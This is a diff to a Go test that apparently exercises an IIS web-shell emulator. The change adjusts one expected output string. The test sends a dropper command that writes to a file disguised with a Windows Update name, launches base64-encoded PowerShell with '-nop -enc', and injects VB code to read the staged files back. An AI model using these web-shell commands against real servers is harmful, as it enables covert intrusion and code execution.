@@ -22,7 +22,7 @@ func TestNemesIISProgramDataDrop(t *testing.T) {
 	n.send("GET", "dropper", nil, false, []string{spawn}, "X-C", `/c echo T2>> C:/ProgramData/wuauclt.tmp & powershell -nop -enc `+base64.StdEncoding.EncodeToString(b))
 	rec := n.send("GET", "dropper", nil, false, []string{"Dim r=HttpContext.Current.Response",
 		`r.Write(System.IO.File.ReadAllText("C:\ProgramData\wuauclt.tmp") & "|" & System.IO.File.ReadAllText("C:\ProgramData\wuauclt.ack"))`, "r.End"})
-	if rec.Code != 200 || rec.Body.String() != "T1\r\nT2\r\n|PSRUN\r\n" {
+	if rec.Code != 200 || rec.Body.String() != "T1\r\nT2 \r\n|PSRUN\r\n" { // echo keeps the blank before &
 		t.Errorf("%d %q", rec.Code, rec.Body.String())
 	}
 }
